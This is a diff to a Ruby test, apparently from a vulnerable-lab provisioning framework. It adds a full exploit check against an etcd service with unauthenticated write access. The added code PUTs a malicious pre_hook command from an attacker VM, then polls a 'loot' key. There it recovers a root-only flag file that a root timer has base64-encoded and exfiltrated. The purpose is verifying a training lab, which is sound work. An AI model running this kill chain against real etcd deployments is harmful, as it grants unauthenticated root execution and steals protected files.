@@ -1,4 +1,6 @@
 require 'shellwords'
+require 'json'
+require 'base64'
 require_relative '../../../../../lib/post_provision_test'
 
 class EtcdWritableJobHookTest < PostProvisionTest
@@ -97,7 +99,78 @@ class EtcdWritableJobHookTest < PostProvisionTest
       end
     end
 
-    # TODO tier 3 (exploit): hand-written — from the attacker VM, curl a PUT of a new pre_hook value that writes the root-only flag into another etcd key, then poll a GET of that key until the flag appears (within 2 minutes)
+    # Tier 3 (exploit): the whole kill chain from the attacker VM. etcd listens
+    # on 0.0.0.0 with the v2 API enabled, so an unauthenticated attacker can PUT
+    # a new value to the pre_hook key the root timer trusts. We set it to a
+    # command that (as root) reads the root-only flag and writes it, base64'd,
+    # plus `uid`, back into a second etcd key. Within a minute the timer runs it;
+    # the attacker then reads that key and recovers the flag it could never read
+    # directly. base64 keeps a multi-line/quoted flag clean through the v2 JSON
+    # reply and both shells. uid=0 in the reply proves the job ran as root, which
+    # is the <privilege>root_rwx this module declares.
+    tier(3) do
+      name = 'etcd writable pre_hook gives root RCE and flag exfiltration'
+      if base.nil? || flag_text.nil? || flag_path.nil?
+        skip_check(name, 'key_prefix/port or flag inputs absent; cannot drive the exploit', tier: 3)
+      else
+        resolved = resolve_attacker(name, nil, nil, 3)
+        if resolved
+          _attacker, attacker_ip, rhost = resolved
+          loopback = "http://127.0.0.1:#{port}/v2/keys#{prefix}"
+          remote   = "http://#{rhost}:#{port}/v2/keys#{prefix}"
+          marker   = "SECGEN_PWN_#{Time.now.to_i}_#{rand(100000)}"
+
+          # Runs as root inside `sh -c "$HOOK"` on the target once the timer fires.
+          hook = %Q(curl -fs -m 10 -X PUT #{loopback}/loot ) +
+                 %Q(--data-urlencode "value=#{marker} uid=$(id -u) ) +
+                 %Q(b64=$(base64 -w0 #{flag_path} 2>/dev/null)" -o /dev/null)
+
+          # Attacker overwrites the trusted key over the unauthenticated v2 API.
+          put_cmd = "curl -fs -m 10 -X PUT #{Shellwords.escape("#{remote}/pre_hook")} " \
+                    "--data-urlencode #{Shellwords.escape("value=#{hook}")} -o /dev/null " \
+                    "&& echo PUT_OK || echo PUT_FAIL"
+          put = run_on_system(attack_system, put_cmd, timeout: 30)
+          add_evidence('attacker_put', "echo #{Shellwords.escape(put[:stdout].to_s + put[:stderr].to_s)}")
+
+          unless put[:stdout].to_s.include?('PUT_OK')
+            fail_check(name, "could not PUT the pre_hook key over the v2 API from the attacker",
+                       evidence: "--- stdout\n#{put[:stdout]}\n--- stderr\n#{put[:stderr]}", tier: 3)
+            next
+          end
+
+          # Poll the loot key from the attacker until the timer has run our hook.
+          poll = "for i in $(seq 1 30); do B=$(curl -fs -m 5 #{Shellwords.escape("#{remote}/loot")}); " \
+                 "case \"$B\" in *#{marker}*) printf '%s' \"$B\"; exit 0;; esac; sleep 5; done; printf '%s' \"$B\""
+          res  = run_on_system(attack_system, poll, timeout: 200)
+          body = res[:stdout].to_s
+          add_evidence('attacker_loot_read', "echo #{Shellwords.escape(body[0, 4000])}")
+
+          value = begin
+                    JSON.parse(body).dig('node', 'value')
+                  rescue StandardError
+                    nil
+                  end
+
+          if value.nil? || !value.include?(marker)
+            fail_check(name, "flag not exfiltrated to the loot key within ~150 s (timer may not have run the hook)",
+                       evidence: "--- loot GET body\n#{body}", tier: 3)
+          else
+            uid_root  = value =~ /\buid=0\b/
+            b64        = value[/b64=(\S+)/, 1]
+            leaked     = b64 ? (Base64.decode64(b64) rescue '') : ''
+            flag_shown = leaked.include?(flag_text)
+            if uid_root && flag_shown
+              pass_check(name, "attacker PUT the pre_hook key from #{attacker_ip}; the root timer ran it (uid=0) " \
+                               "and the root-only flag came back through the loot key", tier: 3)
+            else
+              fail_check(name, "loot key reached but proof incomplete " \
+                               "(uid=0: #{!uid_root.nil?}, flag recovered: #{flag_shown})",
+                         evidence: "--- loot value\n#{value}", tier: 3)
+            end
+          end
+        end
+      end
+    end
   end
 end
 
